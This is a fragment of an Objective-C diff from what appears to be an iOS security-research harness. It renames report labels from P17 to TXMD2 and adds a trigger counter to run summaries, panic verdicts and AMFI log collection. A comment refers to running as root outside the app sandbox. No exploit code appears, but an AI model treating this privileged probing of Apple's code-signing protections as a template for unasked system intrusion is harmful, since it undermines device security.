-            KPXT4Out(report, @"P17-MODE v7.21 startIdx=%ld totalRuns=%lu prevBootChanged=%d prevStage=%@", p17StartIdx, (unsigned long)cRuns.count, bootChanged, prevStageStr.length ? prevStageStr : @"(none)");
+            KPXT4Out(report, @"TXMD2-MODE v7.22 startIdx=%ld totalRuns=%lu prevBootChanged=%d prevStage=%@", p17StartIdx, (unsigned long)cRuns.count, bootChanged, prevStageStr.length ? prevStageStr : @"(none)");
             for (NSUInteger ri = 0; ri < cRuns.count; ri++) {
                 @autoreleasepool {
                     if (ldBroken || !ls.havePending) {
@@ -4645,17 +4737,17 @@ static NSData *KPXTProf17FreshUUIDEContent(NSData *ecIn, NSString **outUuid) {
             }
 
             gKPTMatrixEndDate = [NSDate dateWithTimeIntervalSinceNow:1.0];
-            NSString *p17Verdict = (!ldBroken) ? @"V721_P17_COMPLETED_NO_PANIC" : @"V721_P17_STOPPED_OR_BROKEN";
+            NSString *p17Verdict = (!ldBroken) ? @"V722_TXMD2_COMPLETED_NO_PANIC" : @"V722_TXMD2_STOPPED_OR_BROKEN";
             self.lastRunPassed = !ldBroken;
             KPXT4WriteSmallSync(p17IdxPath, [@"0\n" dataUsingEncoding:NSUTF8StringEncoding]);
             KPXT4FsyncDir(docsDir);
-            KPXT4Out(report, @"P17 Summary: runs=%lu done=%lu spawnOK=%lu skip=%lu broken=%d verdict=%@", (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK, (unsigned long)cSkip, ldBroken, p17Verdict);
+            KPXT4Out(report, @"TXMD2 Summary: runs=%lu done=%lu spawnOK=%lu trig=%lu skip=%lu broken=%d verdict=%@", (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken, p17Verdict);
             KPXT4Out(report, @"VERDICT: %@", p17Verdict);
-            self.statusSummary = [NSString stringWithFormat:@"P17 done=%lu/%lu spawnOK=%lu broken=%d %@", (unsigned long)cDone, (unsigned long)cRuns.count, (unsigned long)cSpawnOK, ldBroken, p17Verdict];
+            self.statusSummary = [NSString stringWithFormat:@"v7.22 done=%lu/%lu spawnOK=%lu trig=%lu broken=%d %@", (unsigned long)cDone, (unsigned long)cRuns.count, (unsigned long)cSpawnOK, (unsigned long)cTrig, ldBroken, p17Verdict];
             [KPLog.shared clearBreadcrumb];
             gKPTMatrixEndDate = [NSDate dateWithTimeIntervalSinceNow:1.0];
-            KPXT4Out(report, @"P17 matrix done (verdict=%@); proceeding to txm75.logarchive collection + OSLogStore AMFI reader (allow ~90s)", p17Verdict);
-            KPXT4SetDurableStage([NSString stringWithFormat:@"p17_oslog_collection_start verdict=%@", p17Verdict]);
+            KPXT4Out(report, @"TXMD2 matrix done (verdict=%@); proceeding to txm75.logarchive collection + OSLogStore AMFI reader (allow ~90s)", p17Verdict);
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v722_oslog_collection_start verdict=%@", p17Verdict]);
 
             // Root launchd runs Apple `/usr/bin/log show` directly (outside app sandbox; AMFI logs live in logd via os_log)
             KPXT4SetDurableStage(@"v720_archive_copy_begin");
